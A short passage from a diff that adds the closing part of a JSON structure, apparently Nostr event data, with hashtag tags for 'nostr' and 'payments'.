+     "t",
+     "nostr"
+    ],
+    [
+     "t",
+     "payments"
+    ]
+   ]
+  }
+ ]
+}
